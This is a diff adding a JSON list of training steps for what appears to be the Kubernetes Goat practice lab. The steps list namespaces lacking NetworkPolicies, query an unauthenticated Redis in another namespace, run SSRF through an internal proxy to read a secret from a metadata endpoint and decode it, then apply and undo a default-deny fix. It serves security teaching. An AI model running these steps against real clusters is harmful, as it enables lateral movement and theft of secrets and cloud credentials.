@@ -1,0 +1,38 @@
+[
+  {
+    "title": "Which namespaces have any NetworkPolicy?",
+    "cmd": "kubectl get networkpolicy -A",
+    "see": "Platform namespaces (`argocd`, `flux-system`) ship their own policies, but the application namespaces — `default`, `big-monolith`, `secure-middleware` — have **none**.",
+    "why": "No policy on the app namespaces = every pod there can reach every other pod."
+  },
+  {
+    "title": "Cross-namespace access to an unauthenticated Redis",
+    "cmd": "kubectl -n big-monolith exec deploy/hunger-check-deployment -- sh -c '(printf \"KEYS *\\r\\n\"; sleep 2) | curl -s -m4 telnet://cache-store-service.secure-middleware:6379'",
+    "see": "`SECRETSTUFF`: a key name from another namespace's cache.",
+    "why": "A pod in one department read another department's storage. Namespaces are not walls."
+  },
+  {
+    "title": "SSRF through the internal API proxy",
+    "cmd": "kubectl port-forward --address 127.0.0.1 svc/internal-proxy-api-service 1232:3000",
+    "see": "Open http://127.0.0.1:1232, enter endpoint `http://metadata-db/latest/secrets/kubernetes-goat`, method `GET`, press submit. The response contains a base64 `data` value.",
+    "why": "Exactly like web SSRF, but the target is inside the cluster."
+  },
+  {
+    "title": "Decode what SSRF returned",
+    "cmd": "echo '<paste the data value>' | base64 -d; echo",
+    "see": "A `k8s-goat-...` secret.",
+    "why": "In real clouds the same trick returns cloud credentials."
+  },
+  {
+    "title": "Fix it: default-deny in secure-middleware, then retest",
+    "cmd": "kubectl apply -f - <<'EOF'\napiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata: {name: default-deny-ingress, namespace: secure-middleware}\nspec: {podSelector: {}, policyTypes: [Ingress]}\nEOF\nkubectl -n big-monolith exec deploy/hunger-check-deployment -- sh -c '(printf \"KEYS *\\r\\n\"; sleep 2) | curl -s -m4 telnet://cache-store-service.secure-middleware:6379'; echo \"exit=$?\"",
+    "see": "No `SECRETSTUFF` this time: the connection is blocked. curl reports exit code 28 (timeout) in both runs, so judge by the data, not the exit code.",
+    "why": "Proving the fix works is part of the job (retesting)."
+  },
+  {
+    "title": "Undo the fix so the lab stays vulnerable",
+    "cmd": "kubectl -n secure-middleware delete networkpolicy default-deny-ingress",
+    "see": "`networkpolicy ... deleted`.",
+    "why": "Keep the practice lab in its original state for the next person."
+  }
+]
